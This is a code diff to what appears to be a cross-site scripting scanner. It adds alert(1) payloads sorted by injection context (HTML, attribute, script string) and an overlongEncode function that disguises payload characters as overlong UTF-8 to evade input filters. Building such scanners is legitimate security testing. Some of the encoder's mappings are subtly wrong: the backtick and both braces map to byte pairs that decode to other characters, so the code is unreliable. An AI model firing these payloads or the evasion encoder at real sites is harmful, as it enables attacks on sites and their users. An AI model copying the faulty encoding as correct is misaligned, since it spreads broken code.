@@ -5,11 +5,18 @@ const payloads = {
     '<script>alert(1)</script>',
     '"><img src=x onerror=alert(1)>',
     '<svg onload=alert(1)>',
+    '<details open ontoggle=alert(1)>',
+    '<marquee onstart=alert(1)>',
+    '<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click</text></a></svg>',
+    '<script src="data:text/javascript,alert(1)"></script>',
+    '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>',
   ],
   attribute: [
     '"><img src=x onerror=alert(1)>',
     '" onmouseover="alert(1)',
+    '" autofocus onfocus=alert(1) x="',
     "'><svg onload=alert(1)>",
+    "' onmouseover='alert(1)",
   ],
   tag: [
     '><script>alert(1)</script>',
@@ -18,7 +25,7 @@ const payloads = {
   script: [BREAKOUT],
   'script-string:single': [BREAKOUT, "';alert(1)//"],
   'script-string:double': [BREAKOUT, '";alert(1)//'],
-  'script-string:backtick': [BREAKOUT, '`;alert(1)//'],
+  'script-string:backtick': [BREAKOUT, '`;alert(1)//', '${alert(1)}'],
 };
 
 const extraPayloads = {};
@@ -29,4 +36,15 @@ export function setExtraPayloads(context, list) {
 
 export function payloadsFor(context) {
   return [...(payloads[context] || payloads.html), ...(extraPayloads[context] || [])];
+}
+
+export function overlongEncode(payload) {
+  return encodeURIComponent(payload)
+    .replace(/%3C/gi, '%C0%BC')
+    .replace(/%3E/gi, '%C0%BE')
+    .replace(/%7B/gi, '%C0%BB')
+    .replace(/%7D/gi, '%C0%BD')
+    .replace(/%60/gi, '%C0%A0')
+    .replace(/\(/g, '%C0%A8')
+    .replace(/\)/g, '%C0%A9');
 }
